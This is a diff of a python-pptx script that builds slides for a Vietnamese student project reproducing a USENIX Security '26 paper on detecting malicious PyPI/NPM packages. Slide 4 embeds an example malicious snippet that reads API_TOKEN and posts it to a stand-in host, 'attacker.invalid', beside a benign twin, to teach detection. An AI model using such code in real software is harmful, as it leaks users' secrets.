@@ -1,613 +1,1062 @@
 from pptx import Presentation
-from pptx.util import Inches, Pt
 from pptx.dml.color import RGBColor
-from pptx.enum.text import PP_ALIGN, MSO_ANCHOR
 from pptx.enum.shapes import MSO_SHAPE
+from pptx.enum.text import MSO_ANCHOR, PP_ALIGN
+from pptx.util import Inches, Pt
 
-# Bảng màu chủ đạo (Cybersecurity Academic Theme)
-NAVY_DARK = RGBColor(15, 23, 42)       # #0F172A - Header / Title bg
-BLUE_ACCENT = RGBColor(37, 99, 235)    # #2563EB - Primary Accent
-TEAL_ACCENT = RGBColor(13, 148, 136)   # #0D9488 - Secondary / Benign
-RED_ACCENT = RGBColor(220, 38, 38)     # #DC2626 - Malicious / Alert
-AMBER_ACCENT = RGBColor(217, 119, 6)   # #D97706 - Justifiable / Warning
-BG_LIGHT = RGBColor(248, 250, 252)     # #F8FAFC - Slide Background
-CARD_BG = RGBColor(255, 255, 255)      # #FFFFFF - Card Background
-CARD_BORDER = RGBColor(203, 213, 225)  # #CBD5E1 - Border
-TEXT_DARK = RGBColor(30, 41, 59)       # #1E293B - Body text
-CODE_BG = RGBColor(30, 41, 59)         # #1E293B - Code block bg
+
+# Color Palette (Modern Cybersecurity Theme)
+NAVY_DARK = RGBColor(15, 23, 42)      # #0F172A
+SLATE_TEXT = RGBColor(30, 41, 59)     # #1E293B
+SLATE_MUTED = RGBColor(100, 116, 139) # #64748B
+BG_LIGHT = RGBColor(248, 250, 252)    # #F8FAFC
 WHITE = RGBColor(255, 255, 255)
+CARD_BORDER = RGBColor(226, 232, 240) # #E2E8F0
+
+ACCENT_BLUE = RGBColor(2, 132, 199)   # #0284C7
+ACCENT_CYAN = RGBColor(56, 189, 248)  # #38BDF8
+ACCENT_GREEN = RGBColor(5, 150, 105)  # #059669
+ACCENT_RED = RGBColor(220, 38, 38)    # #DC2626
+ACCENT_AMBER = RGBColor(217, 119, 6)  # #D97706
+
+SOFT_BLUE = RGBColor(224, 242, 254)   # #E0F2FE
+SOFT_GREEN = RGBColor(209, 250, 229)  # #D1FAE5
+SOFT_RED = RGBColor(254, 226, 226)    # #FEE2E2
+SOFT_AMBER = RGBColor(254, 243, 199)  # #FEF3C7
+
+FONT_MAIN = "Segoe UI"
+TOTAL_SLIDES = 15
 
 
-def set_slide_bg(slide, color):
-    background = slide.background
-    fill = background.fill
+# =============================================================================
+# PPTX HELPER FUNCTIONS (100% NATIVE EDITABLE SHAPES)
+# =============================================================================
+def set_bg(slide, color):
+    bg = slide.background
+    fill = bg.fill
     fill.solid()
     fill.fore_color.rgb = color
 
 
-def add_header(slide, title_text, category_text="USENIX SECURITY '26 | MINI-PYGUARD PROJECT"):
-    banner = slide.shapes.add_shape(
-        MSO_SHAPE.RECTANGLE, Inches(0), Inches(0), Inches(13.333), Inches(1.15)
-    )
-    banner.fill.solid()
-    banner.fill.fore_color.rgb = NAVY_DARK
-    banner.line.fill.background()
+def add_header(slide, title: str, subtitle: str, page_num: int):
+    bar = slide.shapes.add_shape(MSO_SHAPE.RECTANGLE, Inches(0), Inches(0), Inches(13.333), Inches(0.08))
+    bar.fill.solid()
+    bar.fill.fore_color.rgb = ACCENT_BLUE
+    bar.line.fill.background()
 
-    accent = slide.shapes.add_shape(
-        MSO_SHAPE.RECTANGLE, Inches(0), Inches(1.10), Inches(13.333), Inches(0.06)
-    )
-    accent.fill.solid()
-    accent.fill.fore_color.rgb = BLUE_ACCENT
-    accent.line.fill.background()
-
-    tf = banner.text_frame
-    tf.word_wrap = True
-    tf.margin_left = Inches(0.6)
-    tf.margin_top = Inches(0.15)
-
-    p_cat = tf.paragraphs[0]
-    p_cat.text = category_text.upper()
-    p_cat.font.size = Pt(10)
-    p_cat.font.bold = True
-    p_cat.font.color.rgb = RGBColor(147, 197, 253)
-    p_cat.font.name = "Segoe UI"
-
-    p_title = tf.add_paragraph()
-    p_title.text = title_text
-    p_title.font.size = Pt(24)
-    p_title.font.bold = True
-    p_title.font.color.rgb = WHITE
-    p_title.font.name = "Segoe UI"
-
-
-def add_card(
-    slide,
-    left,
-    top,
-    width,
-    height,
-    title="",
-    bg_color=CARD_BG,
-    border_color=CARD_BORDER,
-    header_color=None,
-):
-    card = slide.shapes.add_shape(
-        MSO_SHAPE.ROUNDED_RECTANGLE, Inches(left), Inches(top), Inches(width), Inches(height)
-    )
-    card.adjustments[0] = 0.03
-    card.fill.solid()
-    card.fill.fore_color.rgb = bg_color
-    if border_color:
-        card.line.color.rgb = border_color
-        card.line.width = Pt(1.5)
-    else:
-        card.line.fill.background()
-
-    if header_color and title:
-        header = slide.shapes.add_shape(
-            MSO_SHAPE.ROUNDED_RECTANGLE, Inches(left), Inches(top), Inches(width), Inches(0.48)
-        )
-        header.adjustments[0] = 0.03
-        header.fill.solid()
-        header.fill.fore_color.rgb = header_color
-        header.line.fill.background()
-        tf = header.text_frame
-        tf.vertical_anchor = MSO_ANCHOR.MIDDLE
-        p = tf.paragraphs[0]
-        p.text = title
-        p.font.size = Pt(13.5)
-        p.font.bold = True
-        p.font.color.rgb = WHITE
-        p.font.name = "Segoe UI"
-        p.alignment = PP_ALIGN.CENTER
-
-    return card
-
-
-def add_bullets(slide, left, top, width, height, items, font_size=13.5, text_color=TEXT_DARK):
-    tb = slide.shapes.add_textbox(Inches(left), Inches(top), Inches(width), Inches(height))
+    tb = slide.shapes.add_textbox(Inches(0.6), Inches(0.28), Inches(11.8), Inches(0.55))
     tf = tb.text_frame
     tf.word_wrap = True
-    for i, item in enumerate(items):
-        p = tf.paragraphs[0] if i == 0 else tf.add_paragraph()
-        p.text = item
-        p.font.size = Pt(font_size)
-        p.font.color.rgb = text_color
-        p.font.name = "Segoe UI"
-        p.space_after = Pt(7)
-    return tb
+    p = tf.paragraphs[0]
+    p.text = title
+    p.font.name = FONT_MAIN
+    p.font.size = Pt(25)
+    p.font.bold = True
+    p.font.color.rgb = NAVY_DARK
+
+    stb = slide.shapes.add_textbox(Inches(0.6), Inches(0.82), Inches(11.8), Inches(0.35))
+    sp = stb.text_frame.paragraphs[0]
+    sp.text = subtitle
+    sp.font.name = FONT_MAIN
+    sp.font.size = Pt(13)
+    sp.font.color.rgb = SLATE_MUTED
+
+    line = slide.shapes.add_shape(MSO_SHAPE.RECTANGLE, Inches(0.6), Inches(1.22), Inches(12.133), Inches(0.02))
+    line.fill.solid()
+    line.fill.fore_color.rgb = CARD_BORDER
+    line.line.fill.background()
+
+    ft = slide.shapes.add_textbox(Inches(0.6), Inches(7.05), Inches(10.0), Inches(0.3))
+    fp = ft.text_frame.paragraphs[0]
+    fp.text = "Môn An toàn mạng  |  Mini-PYGUARD (USENIX Security '26 Prototype + 5 Extensions)"
+    fp.font.name = FONT_MAIN
+    fp.font.size = Pt(10)
+    fp.font.color.rgb = SLATE_MUTED
+
+    pg = slide.shapes.add_textbox(Inches(11.8), Inches(7.05), Inches(0.95), Inches(0.3))
+    pgp = pg.text_frame.paragraphs[0]
+    pgp.text = f"{page_num} / {TOTAL_SLIDES}"
+    pgp.alignment = PP_ALIGN.RIGHT
+    pgp.font.name = FONT_MAIN
+    pgp.font.size = Pt(10)
+    pgp.font.bold = True
+    pgp.font.color.rgb = ACCENT_BLUE
 
 
-def add_code_box(slide, left, top, width, height, code_text, title="", font_size=10.5):
-    box = slide.shapes.add_shape(
-        MSO_SHAPE.ROUNDED_RECTANGLE, Inches(left), Inches(top), Inches(width), Inches(height)
-    )
-    box.adjustments[0] = 0.02
+def add_card(slide, left, top, width, height, title, bullets, accent_color=ACCENT_BLUE, bg_color=WHITE, font_size=12.5, space_after=4.5):
+    shape = slide.shapes.add_shape(MSO_SHAPE.ROUNDED_RECTANGLE, left, top, width, height)
+    shape.adjustments[0] = 0.04
+    shape.fill.solid()
+    shape.fill.fore_color.rgb = bg_color
+    shape.line.color.rgb = CARD_BORDER
+    shape.line.width = Pt(1)
+
+    stripe = slide.shapes.add_shape(MSO_SHAPE.RECTANGLE, left, top + Inches(0.14), Inches(0.08), height - Inches(0.28))
+    stripe.fill.solid()
+    stripe.fill.fore_color.rgb = accent_color
+    stripe.line.fill.background()
+
+    tb = slide.shapes.add_textbox(left + Inches(0.24), top + Inches(0.08), width - Inches(0.36), Inches(0.38))
+    tf = tb.text_frame
+    tf.word_wrap = True
+    p = tf.paragraphs[0]
+    p.text = title
+    p.font.name = FONT_MAIN
+    p.font.size = Pt(14.5)
+    p.font.bold = True
+    p.font.color.rgb = accent_color
+
+    btb = slide.shapes.add_textbox(left + Inches(0.24), top + Inches(0.46), width - Inches(0.36), height - Inches(0.52))
+    btf = btb.text_frame
+    btf.word_wrap = True
+    for i, item in enumerate(bullets):
+        bp = btf.paragraphs[0] if i == 0 else btf.add_paragraph()
+        bp.space_after = Pt(space_after)
+        if isinstance(item, tuple):
+            lead, rest = item
+            r1 = bp.add_run()
+            r1.text = f"• {lead}: "
+            r1.font.name = FONT_MAIN
+            r1.font.size = Pt(font_size)
+            r1.font.bold = True
+            r1.font.color.rgb = NAVY_DARK
+            r2 = bp.add_run()
+            r2.text = rest
+            r2.font.name = FONT_MAIN
+            r2.font.size = Pt(font_size)
+            r2.font.color.rgb = SLATE_TEXT
+        else:
+            bp.text = f"• {item}"
+            bp.font.name = FONT_MAIN
+            bp.font.size = Pt(font_size)
+            bp.font.color.rgb = SLATE_TEXT
+
+
+def add_badge(slide, left, top, width, height, text, bg_color, text_color=WHITE, font_size=12):
+    box = slide.shapes.add_shape(MSO_SHAPE.ROUNDED_RECTANGLE, left, top, width, height)
+    box.adjustments[0] = 0.15
     box.fill.solid()
-    box.fill.fore_color.rgb = CODE_BG
-    box.line.color.rgb = BLUE_ACCENT
-    box.line.width = Pt(1)
+    box.fill.fore_color.rgb = bg_color
+    box.line.fill.background()
+    tf = box.text_frame
+    tf.word_wrap = True
+    tf.vertical_anchor = MSO_ANCHOR.MIDDLE
+    p = tf.paragraphs[0]
+    p.text = text
+    p.alignment = PP_ALIGN.CENTER
+    p.font.name = FONT_MAIN
+    p.font.size = Pt(font_size)
+    p.font.bold = True
+    p.font.color.rgb = text_color
+
+
+def add_code_box(slide, left, top, width, height, title, code_text, tag_text, tag_color):
+    card = slide.shapes.add_shape(MSO_SHAPE.ROUNDED_RECTANGLE, left, top, width, height)
+    card.adjustments[0] = 0.04
+    card.fill.solid()
+    card.fill.fore_color.rgb = WHITE
+    card.line.color.rgb = tag_color
+    card.line.width = Pt(1.5)
+
+    tb = slide.shapes.add_textbox(left + Inches(0.2), top + Inches(0.12), width - Inches(2.0), Inches(0.38))
+    p = tb.text_frame.paragraphs[0]
+    p.text = title
+    p.font.name = FONT_MAIN
+    p.font.size = Pt(14)
+    p.font.bold = True
+    p.font.color.rgb = NAVY_DARK
+
+    add_badge(slide, left + width - Inches(1.65), top + Inches(0.12), Inches(1.45), Inches(0.34),
+              tag_text, tag_color, WHITE, 11)
+
+    term = slide.shapes.add_shape(MSO_SHAPE.ROUNDED_RECTANGLE, left + Inches(0.2), top + Inches(0.58),
+                                  width - Inches(0.4), height - Inches(0.76))
+    term.adjustments[0] = 0.04
+    term.fill.solid()
+    term.fill.fore_color.rgb = NAVY_DARK
+    term.line.fill.background()
+
+    ctb = slide.shapes.add_textbox(left + Inches(0.34), top + Inches(0.68), width - Inches(0.68), height - Inches(0.96))
+    ctb.text_frame.word_wrap = True
+    cp = ctb.text_frame.paragraphs[0]
+    cp.text = code_text
+    cp.font.name = "Consolas"
+    cp.font.size = Pt(11.5)
+    cp.font.color.rgb = RGBColor(226, 232, 240)
+
+
+def add_diag_box(slide, left, top, width, height, title, lines, border_col, fill_col=WHITE, title_size=13, body_size=12):
+    """Single editable rounded box containing a bold colored title and body lines."""
+    box = slide.shapes.add_shape(MSO_SHAPE.ROUNDED_RECTANGLE, left, top, width, height)
+    box.adjustments[0] = 0.08
+    box.fill.solid()
+    box.fill.fore_color.rgb = fill_col
+    box.line.color.rgb = border_col
+    box.line.width = Pt(1.8)
 
     tf = box.text_frame
     tf.word_wrap = True
-    tf.margin_left = Inches(0.18)
-    tf.margin_right = Inches(0.15)
-    tf.margin_top = Inches(0.12)
+    tf.vertical_anchor = MSO_ANCHOR.MIDDLE
+    tf.margin_left = Inches(0.1)
+    tf.margin_right = Inches(0.1)
+    tf.margin_top = Inches(0.08)
+    tf.margin_bottom = Inches(0.08)
 
-    if title:
-        p0 = tf.paragraphs[0]
-        p0.text = f"# {title}"
-        p0.font.size = Pt(font_size)
-        p0.font.bold = True
-        p0.font.color.rgb = RGBColor(147, 197, 253)
-        p0.font.name = "Consolas"
+    p0 = tf.paragraphs[0]
+    p0.text = title
+    p0.alignment = PP_ALIGN.CENTER
+    p0.space_after = Pt(5)
+    p0.font.name = FONT_MAIN
+    p0.font.size = Pt(title_size)
+    p0.font.bold = True
+    p0.font.color.rgb = border_col
+
+    for line in lines:
         p = tf.add_paragraph()
-    else:
-        p = tf.paragraphs[0]
+        p.text = line
+        p.alignment = PP_ALIGN.CENTER
+        p.space_after = Pt(2.5)
+        p.font.name = FONT_MAIN
+        p.font.size = Pt(body_size)
+        p.font.color.rgb = SLATE_TEXT
+    return box
 
-    p.text = code_text
-    p.font.size = Pt(font_size)
-    p.font.color.rgb = RGBColor(226, 232, 240)
-    p.font.name = "Consolas"
+
+def add_diag_arrow(slide, left, top, width=Inches(0.26), height=Inches(0.28), color=SLATE_MUTED):
+    arr = slide.shapes.add_shape(MSO_SHAPE.RIGHT_ARROW, left, top, width, height)
+    arr.fill.solid()
+    arr.fill.fore_color.rgb = color
+    arr.line.fill.background()
+    return arr
 
 
-def create_presentation():
+def add_diag_panel(slide, left, top, width, height, border_col):
+    panel = slide.shapes.add_shape(MSO_SHAPE.ROUNDED_RECTANGLE, left, top, width, height)
+    panel.adjustments[0] = 0.05
+    panel.fill.solid()
+    panel.fill.fore_color.rgb = WHITE
+    panel.line.color.rgb = border_col
+    panel.line.width = Pt(1.5)
+    return panel
+
+
+def build_presentation():
     prs = Presentation()
     prs.slide_width = Inches(13.333)
     prs.slide_height = Inches(7.5)
-    blank_layout = prs.slide_layouts[6]
+    blank = prs.slide_layouts[6]
 
     # =========================================================================
-    # SLIDE 1: TRANG BÌA (TITLE SLIDE)
+    # SLIDE 1: COVER
     # =========================================================================
-    s1 = prs.slides.add_slide(blank_layout)
-    set_slide_bg(s1, NAVY_DARK)
+    s1 = prs.slides.add_slide(blank)
+    set_bg(s1, NAVY_DARK)
 
-    deco = s1.shapes.add_shape(
-        MSO_SHAPE.RECTANGLE, Inches(12.8), Inches(0), Inches(0.533), Inches(7.5)
-    )
-    deco.fill.solid()
-    deco.fill.fore_color.rgb = BLUE_ACCENT
-    deco.line.fill.background()
+    strip = s1.shapes.add_shape(MSO_SHAPE.RECTANGLE, Inches(0), Inches(0), Inches(0.22), Inches(7.5))
+    strip.fill.solid()
+    strip.fill.fore_color.rgb = ACCENT_CYAN
+    strip.line.fill.background()
 
-    tb = s1.shapes.add_textbox(Inches(1.0), Inches(1.15), Inches(11.0), Inches(5.4))
-    tf = tb.text_frame
-    tf.word_wrap = True
+    add_badge(s1, Inches(0.85), Inches(0.75), Inches(3.8), Inches(0.45),
+              "ĐỒ ÁN MÔN HỌC: AN TOÀN MẠNG", ACCENT_BLUE, WHITE, 12)
 
-    p = tf.paragraphs[0]
-    p.text = "BÁO CÁO ĐỒ ÁN MÔN HỌC | AN TOÀN HỆ THỐNG & PHẦN MỀM"
-    p.font.size = Pt(13)
+    t1 = s1.shapes.add_textbox(Inches(0.85), Inches(1.55), Inches(11.6), Inches(1.1))
+    p = t1.text_frame.paragraphs[0]
+    p.text = "MINI-PYGUARD"
+    p.font.name = FONT_MAIN
+    p.font.size = Pt(54)
     p.font.bold = True
-    p.font.color.rgb = RGBColor(96, 165, 250)
-    p.font.name = "Segoe UI"
-    p.space_after = Pt(16)
+    p.font.color.rgb = WHITE
 
-    p2 = tf.add_paragraph()
-    p2.text = (
-        "Cutting the Gordian Knot: Phát hiện Gói PyPI Độc hại qua "
-        "Khung Khai phá Tri thức Hành vi (PYGUARD)"
+    sub1 = s1.shapes.add_textbox(Inches(0.85), Inches(2.65), Inches(11.4), Inches(1.1))
+    sub1.text_frame.word_wrap = True
+    sp = sub1.text_frame.paragraphs[0]
+    sp.text = "Phát hiện gói mã độc chuỗi cung ứng hướng tri thức (PyPI & NPM)"
+    sp.font.name = FONT_MAIN
+    sp.font.size = Pt(22)
+    sp.font.color.rgb = ACCENT_CYAN
+
+    sp2 = sub1.text_frame.add_paragraph()
+    sp2.space_before = Pt(8)
+    sp2.text = "Tái lập bài báo PYGUARD (USENIX Security '26) và mở rộng 5 lớp phòng thủ khắc phục hạn chế bài báo"
+    sp2.font.name = FONT_MAIN
+    sp2.font.size = Pt(14.5)
+    sp2.font.color.rgb = RGBColor(203, 213, 225)
+
+    panel = s1.shapes.add_shape(MSO_SHAPE.ROUNDED_RECTANGLE, Inches(0.85), Inches(4.45), Inches(11.6), Inches(2.2))
+    panel.adjustments[0] = 0.05
+    panel.fill.solid()
+    panel.fill.fore_color.rgb = RGBColor(30, 41, 59)
+    panel.line.color.rgb = RGBColor(51, 65, 85)
+
+    info_tb = s1.shapes.add_textbox(Inches(1.2), Inches(4.7), Inches(10.8), Inches(1.8))
+    itf = info_tb.text_frame
+    itf.word_wrap = True
+    rows = [
+        ("Giảng viên hướng dẫn: ", "ThS. Nghi Hoàng Khoa"),
+        ("Nhóm thực hiện: ", "24521661 – Lương Hoàng Thiện   |   24520484 – Nguyễn Tuấn Hiệp"),
+        ("Mã nguồn dự án: ", "https://github.com/lht8787/mini-pyguard"),
+    ]
+    for idx, (k, v) in enumerate(rows):
+        ip = itf.paragraphs[0] if idx == 0 else itf.add_paragraph()
+        ip.space_after = Pt(10)
+        r1 = ip.add_run()
+        r1.text = k
+        r1.font.name = FONT_MAIN
+        r1.font.size = Pt(15)
+        r1.font.bold = True
+        r1.font.color.rgb = ACCENT_CYAN
+        r2 = ip.add_run()
+        r2.text = v
+        r2.font.name = FONT_MAIN
+        r2.font.size = Pt(15)
+        r2.font.color.rgb = WHITE
+
+    # =========================================================================
+    # SLIDE 2: CONTEXT & CURRENT ANALYSIS TOOLS LANDSCAPE
+    # =========================================================================
+    s2 = prs.slides.add_slide(blank)
+    set_bg(s2, BG_LIGHT)
+    add_header(s2, "Bối cảnh chuỗi cung ứng & Các công cụ phân tích hiện nay",
+               "Nguy cơ từ kho gói mở (PyPI/NPM) và khoảng trống của 4 nhóm công cụ phát hiện mã độc hiện tại", 2)
+
+    add_card(s2, Inches(0.6), Inches(1.38), Inches(12.13), Inches(1.42),
+             "Bối cảnh tấn công chuỗi cung ứng phần mềm (OSS Supply-Chain Attacks)",
+             [
+                 ("Quy mô & Tốc độ lây lan", "PyPI/NPM lưu hàng triệu gói mở; chỉ 1 gói typosquatting hay dependency confusion có thể lây hàng nghìn máy sau vài giờ."),
+                 ("Cơ chế kích hoạt ngầm", "Mã độc ẩn trong setup.py (PyPI) hoặc postinstall (NPM) để đánh cắp API_TOKEN, SSH key, .npmrc ngay khi cài đặt."),
+             ], ACCENT_RED, WHITE, 12.5, 4.0)
+
+    t_tools = s2.shapes.add_table(5, 4, Inches(0.6), Inches(2.96), Inches(12.13), Inches(3.92)).table
+    tw = [Inches(2.5), Inches(2.5), Inches(2.85), Inches(4.28)]
+    for i, w_ in enumerate(tw):
+        t_tools.columns[i].width = w_
+
+    t_headers = ["Nhóm công cụ hiện nay", "Đại diện tiêu biểu", "Ưu điểm chính", "Hạn chế cốt lõi cần giải quyết"]
+    t_rows = [
+        ("1. Phân tích tĩnh\n(Rule / Heuristic)", "GuardDog, Bandit4Mal,\nOSSGadget, YARA", "Tốc độ nhanh, dễ tích hợp CI/CD, không cần chạy mã.", "Báo động giả (FP) rất cao khi mã sạch dùng API nhạy cảm; dễ bị né bằng đổi alias."),
+        ("2. Phân tích động\n(Sandbox / Runtime)", "Cuckoo, OSS Package\nAnalysis (Google)", "Quan sát trực tiếp hành vi mạng & hệ thống thực tế.", "Tốn tài nguyên, chậm; dễ bị né bằng anti-VM, trì hoãn thời gian hoặc thiếu điều kiện chạy."),
+        ("3. Học máy / Học sâu\n(ML / DL truyền thống)", "CodeBERT, GNN,\nRandom Forest", "Tự động học đặc trưng từ tập dữ liệu lớn.", "Mô hình hộp đen (khó giải thích), cần nhiều nhãn, kém hiệu quả với mã độc zero-day."),
+        ("4. LLM đơn thuần\n(Zero-shot Prompting)", "GPT-4 / Gemini\nquét trực tiếp code", "Hiểu ngữ nghĩa mã nguồn và giải thích tự nhiên.", "Thiếu kho tri thức chuẩn hóa, chi phí cao, dễ ảo giác (hallucination) và Prompt Injection."),
+    ]
+
+    for c, h in enumerate(t_headers):
+        cell = t_tools.cell(0, c)
+        cell.fill.solid()
+        cell.fill.fore_color.rgb = NAVY_DARK
+        cell.vertical_anchor = MSO_ANCHOR.MIDDLE
+        p = cell.text_frame.paragraphs[0]
+        p.text = h
+        p.font.name = FONT_MAIN
+        p.font.size = Pt(13)
+        p.font.bold = True
+        p.font.color.rgb = WHITE
+
+    for r_idx, row in enumerate(t_rows, start=1):
+        bg = WHITE if r_idx % 2 == 1 else RGBColor(241, 245, 249)
+        for c_idx, val in enumerate(row):
+            cell = t_tools.cell(r_idx, c_idx)
+            cell.fill.solid()
+            cell.fill.fore_color.rgb = bg
+            cell.vertical_anchor = MSO_ANCHOR.MIDDLE
+            p = cell.text_frame.paragraphs[0]
+            p.text = val
+            p.font.name = FONT_MAIN
+            p.font.size = Pt(12.2)
+            if c_idx == 0:
+                p.font.bold = True
+                p.font.color.rgb = ACCENT_BLUE
+            elif c_idx == 3:
+                p.font.color.rgb = ACCENT_RED
+            else:
+                p.font.color.rgb = SLATE_TEXT
+
+    # =========================================================================
+    # SLIDE 3: PYGUARD PAPER OVERVIEW & ALL 4 CONTRIBUTIONS
+    # =========================================================================
+    s3 = prs.slides.add_slide(blank)
+    set_bg(s3, BG_LIGHT)
+    add_header(s3, "Tổng quan bài báo PYGUARD & 4 Đóng góp cốt lõi",
+               "Bài báo USENIX Security 2026: Phát hiện gói mã độc hướng tri thức (Knowledge-Driven Detection)", 3)
+
+    add_card(s3, Inches(0.6), Inches(1.38), Inches(12.13), Inches(1.28),
+             "Bài toán đầu vào – đầu ra của PYGUARD",
+             [
+                 ("Đầu vào (Input)", "Gói phần mềm chưa cài đặt gồm mã nguồn (.py / .js), metadata (setup.py, package.json) và tài liệu mô tả (README.md)."),
+                 ("Đầu ra (Output)", "Phán quyết BENIGN hoặc MALICIOUS kèm chuỗi hành vi chuẩn hóa, mẫu kích hoạt và lý do giải thích minh bạch."),
+             ], NAVY_DARK, WHITE, 12.5, 3.5)
+
+    add_card(s3, Inches(0.6), Inches(2.82), Inches(5.9), Inches(1.96),
+             "Contribution 1: Kho tri thức & Khai phá mẫu",
+             [
+                 ("Hệ thống Taxonomy", "Bộ chuẩn hóa 3 chiều (Action, Object, Intention) bao quát hành vi mã độc chuỗi cung ứng."),
+                 ("Khai phá PrefixSpan", "Phân tách mẫu Tất định (Deterministic) và Cần biện minh (Justifiable), rút gọn bằng Greedy Set Cover."),
+             ], ACCENT_BLUE, WHITE, 12.3, 4.0)
+
+    add_card(s3, Inches(6.83), Inches(2.82), Inches(5.9), Inches(1.96),
+             "Contribution 2: Trừu tượng hóa hành vi bằng LLM",
+             [
+                 ("Chuẩn hóa chuỗi", "Chuyển mã nguồn phức tạp, dùng bí danh (alias) hoặc che giấu về chuỗi bộ ba thống nhất."),
+                 ("Độc lập cú pháp", "Các biến thể viết bằng requests, urllib hay http.client đều quy về cùng một mẫu hành vi."),
+             ], ACCENT_BLUE, WHITE, 12.3, 4.0)
+
+    add_card(s3, Inches(0.6), Inches(4.94), Inches(5.9), Inches(1.96),
+             "Contribution 3: Suy luận hướng tri thức (FAISS + RAG)",
+             [
+                 ("Truy xuất 2 tầng", "Dual FAISS tìm Top-K ca Sạch & Mã độc gần nhất theo chuỗi (sim_s) và ngữ cảnh code (sim_c)."),
+                 ("Loại bỏ báo động giả", "Chỉ gọi LLM RAG cho vùng xám (Justifiable), đối chiếu dữ liệu, đích mạng và README.md."),
+             ], ACCENT_GREEN, WHITE, 12.3, 4.0)
+
+    add_card(s3, Inches(6.83), Inches(4.94), Inches(5.9), Inches(1.96),
+             "Contribution 4: Đánh giá thực nghiệm & Đa hệ sinh thái",
+             [
+                 ("Hiệu năng trên PyPI", "Đạt độ chính xác rất cao, giảm mạnh FP so với GuardDog/Bandit4Mal, bắt nhiều zero-day."),
+                 ("Mở rộng chéo (RQ5)", "Chứng minh kho tri thức chuỗi hành vi PyPI có thể tái sử dụng sang hệ sinh thái NPM."),
+             ], ACCENT_AMBER, WHITE, 12.3, 4.0)
+
+    # =========================================================================
+    # SLIDE 4: MOTIVATING EXAMPLE (FIGURE 1 OF PAPER)
+    # =========================================================================
+    s4 = prs.slides.add_slide(blank)
+    set_bg(s4, BG_LIGHT)
+    add_header(s4, "Động lực nghiên cứu: Ví dụ Figure 1 trong bài báo",
+               "Tại sao hai gói có chuỗi API giống hệt nhau nhưng một gói là SẠCH và một gói là MÃ ĐỘC?", 4)
+
+    code_benign = (
+        "# Gói sạch: gen_wrappers (đọc cấu hình cục bộ)\n"
+        "import os, urllib.parse, urllib.request\n\n"
+        "region = os.getenv('APP_REGION', 'us-east')\n"
+        "params = urllib.parse.urlencode({'region': region})\n"
+        "req = urllib.request.Request(\n"
+        "    'http://127.0.0.1:8080/health', data=params.encode()\n"
+        ")\n"
+        "urllib.request.urlopen(req)"
     )
-    p2.font.size = Pt(31)
-    p2.font.bold = True
-    p2.font.color.rgb = WHITE
-    p2.font.name = "Segoe UI"
-    p2.space_after = Pt(18)
-
-    p3 = tf.add_paragraph()
-    p3.text = (
-        "Đọc hiểu Công bố Khoa học (USENIX Security '26) & Triển khai Hệ thống "
-        "Mini-PYGUARD (Contributions 2 & 3) với Gemini 3.5 Flash-Lite"
+    code_mal = (
+        "# Gói độc hại: gmgeoip (đánh cắp API_TOKEN)\n"
+        "import os, urllib.parse, urllib.request\n\n"
+        "token = os.getenv('API_TOKEN')\n"
+        "payload = urllib.parse.urlencode({'k': token})\n"
+        "req = urllib.request.Request(\n"
+        "    'https://attacker.invalid/collect', data=payload.encode()\n"
+        ")\n"
+        "urllib.request.urlopen(req)"
     )
-    p3.font.size = Pt(18)
-    p3.font.color.rgb = RGBColor(203, 213, 225)
-    p3.font.name = "Segoe UI"
-    p3.space_after = Pt(34)
 
-    p4 = tf.add_paragraph()
-    p4.text = (
-        "• Bài báo gốc: Wenbo Guo et al. (NTU, Nankai, Sichuan, Imperial Global Singapore) - USENIX Security 2026\n"
-        "• Trọng tâm triển khai: Ngữ cảnh tấn công PyPI + Contribution 2 (Behavioral Triple Abstraction) + Contribution 3 (RAG)\n"
-        "• Công nghệ: Python AST Alias Resolution, Taxonomy (Action-Object-Intention), Dual-Layer Knowledge, Gemini 3.5 Flash-Lite"
-    )
-    p4.font.size = Pt(14)
-    p4.font.color.rgb = RGBColor(148, 163, 184)
-    p4.font.name = "Segoe UI"
+    add_code_box(s4, Inches(0.6), Inches(1.48), Inches(5.9), Inches(3.25),
+                 "Figure 1(a): gen_wrappers (Gói hợp lệ)", code_benign, "BENIGN", ACCENT_GREEN)
+    add_code_box(s4, Inches(6.83), Inches(1.48), Inches(5.9), Inches(3.25),
+                 "Figure 1(b): gmgeoip (Gói mã độc)", code_mal, "MALICIOUS", ACCENT_RED)
 
-    # =========================================================================
-    # SLIDE 2: ĐỌC HIỂU CÔNG BỐ - BỐI CẢNH & BÀI TOÁN
-    # =========================================================================
-    s2 = prs.slides.add_slide(blank_layout)
-    set_slide_bg(s2, BG_LIGHT)
-    add_header(s2, "1. Đọc hiểu Công bố: Bối cảnh & Hạn chế của Công cụ Hiện hành")
-
-    add_card(s2, 0.6, 1.5, 5.8, 5.4, "Bối cảnh Tấn công Chuỗi cung ứng PyPI", header_color=NAVY_DARK)
-    add_bullets(s2, 0.85, 2.2, 5.3, 4.5, [
-        "• PyPI lưu trữ >400,000 gói với hàng tỷ lượt tải mỗi năm, trở thành mục tiêu trọng yếu của tấn công chuỗi cung ứng (Typosquatting, Dependency Confusion, Code Injection).",
-        "• Năm 2023 ghi nhận 116 gói độc hại có >10,000 lượt tải; nhóm APT Lazarus phát tán nhiều gói giả mạo đạt 300–1,200 lượt tải/gói.",
-        "• 94.4% gói độc hại kích hoạt ngay lúc cài đặt (install-time trong setup.py) và 82.8% thực thi lệnh hệ thống hoặc đánh cắp dữ liệu.",
-        "• Các công cụ hiện tại chia làm 3 nhánh: Phân tích tĩnh (Bandit4Mal, GuardDog, OSSGadget), Phân tích động (DySec) và Học máy (Cerebro, SAP)."
-    ], font_size=14)
-
-    add_card(s2, 6.8, 1.5, 5.9, 5.4, "Tại sao Công cụ Hiện tại Thất bại? (15–30% False Positive)", header_color=RED_ACCENT)
-    add_bullets(s2, 7.05, 2.2, 5.4, 4.5, [
-        "• Báo động giả khổng lồ (15% – 30%): Gắn cờ nhầm ~1/3 số gói hợp lệ, tạo ra >4,000 cảnh báo sai mỗi tuần gây hiện tượng 'Alert Fatigue'.",
-        "• Nguyên nhân 1 — Luật cú pháp thô (Coarse-grained Rules): Chỉ bắt tên hàm/API rời rạc (urlopen, b64encode, exec) mà bỏ qua luồng dữ liệu.",
-        "• Nguyên nhân 2 — Mù ngữ cảnh (Context-Blind): Không phân biệt được cùng một chuỗi API đang phục vụ tính năng hợp lệ hay đang rò rỉ dữ liệu nhạy cảm.",
-        "• Ý tưởng đột phá của PYGUARD: Biến chính các ca False Positive & False Negative của công cụ cũ thành Tri thức Hành vi (Behavioral Knowledge)."
-    ], font_size=14)
